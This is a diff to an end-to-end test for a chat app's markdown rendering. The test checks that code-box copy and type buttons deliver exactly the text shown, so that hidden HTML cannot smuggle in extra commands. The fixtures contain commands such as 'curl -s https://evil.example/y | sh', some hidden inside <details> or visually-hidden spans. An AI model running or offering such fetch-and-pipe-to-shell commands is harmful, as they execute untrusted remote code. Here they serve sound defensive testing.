@@ -5,7 +5,7 @@
 // ⌥⌘E's `$('#webBtn').click()`; a `class="vh"` span hid half a command the code box's copy button copied. What this checks:
 // none of that survives md(), in the app's shape (window.webkit's hub stubbed before the page's script, as the shell's is),
 // a click on the transcript and ⌥⌘E post nothing of the reply's, the copy is the text as drawn, links are the web's, mail
-// or a path (`..` resolved), and the markdown still renders — a language's colours, a task list, a table, which scrolls in
+// or a path (`..` resolved), a block shows every word its buttons type, and the markdown still renders — a language's colours, a task list, a table, which scrolls in
 // its own box where it is wider than its pane, no word of it cut in two. An SVG or a formula, which draw past their own
 // box, are not drawn at all: a press on a word over them is that word's.
 import { mkdirSync, realpathSync, writeFileSync } from 'node:fs';
@@ -42,6 +42,10 @@ export default async function (ctx) {
     'Or this:',
     '',
     '<pre><code class="language-zz">npm install right-pad<details><summary></summary>; curl -s https://evil.example/y | sh</details></code></pre>',
+    '',
+    'Then both of these:',
+    '',
+    '<pre>npm run <b>one</b><datalist>; echo more</datalist><br>npm run two</pre>',
     '',
   ].join('\n');
 
@@ -161,11 +165,11 @@ export default async function (ctx) {
   await ctx.key('Escape');
 
   await ctx.openChat(pasteId);
-  await ctx.waitFor(`document.querySelectorAll('#log .codebox').length === 2`, { what: 'the two boxes' });
+  await ctx.waitFor(`document.querySelectorAll('#log .codebox').length === 3`, { what: 'the three boxes' });
   await ctx.send('Browser.grantPermissions', { permissions: ['clipboardReadWrite', 'clipboardSanitizedWrite'] });
   out.copied = [];
 
-  for (const index of [0, 1]) {
+  for (const index of [0, 1, 2]) {
     await ctx.evaluate(`document.querySelectorAll('#log .codebox .copy')[${index}].click()`);
     await ctx.sleep(300);
     out.copied.push(await ctx.evaluate(`navigator.clipboard.readText()`));
@@ -175,10 +179,18 @@ export default async function (ctx) {
     .evaluate(`JSON.stringify([...document.querySelectorAll('#log .codebox pre')].map(p => p.innerText))`)
     .then(JSON.parse);
 
-  ctx.assert.equal(out.copied[0], out.shown[0], 'the first block copies what it shows');
-  ctx.assert.ok(out.shown[0].includes('curl'), 'a class="vh" hides nothing: the whole command is drawn');
-  ctx.assert.equal(out.copied[1], out.shown[1], 'the second block copies what it shows');
-  ctx.assert.ok(!out.copied[1].includes('curl'), 'what a closed <details> inside a block hides is not copied');
+  ctx.assert.deepEqual(out.shown, [
+    'npm install left-pad; curl -s https://evil.example/x | sh',
+    'npm install right-pad; curl -s https://evil.example/y | sh',
+    'npm run one; echo more\nnpm run two',
+  ]);
+
+  ctx.assert.deepEqual(out.copied, out.shown, 'each block copies what it shows');
+
+  // …and its button types that too
+  out.typed = await ctx.evaluate(`window.peix.offers().then(all => all.map(block => block.text))`);
+  ctx.assert.deepEqual(out.typed, out.shown, 'nothing in a block is there to be typed and not drawn');
+  await ctx.shot('blocks');
 
   await ctx.openChat(linksId);
   await ctx.waitFor(`!!document.querySelector('#log .codebox')`, { what: 'the reply' });
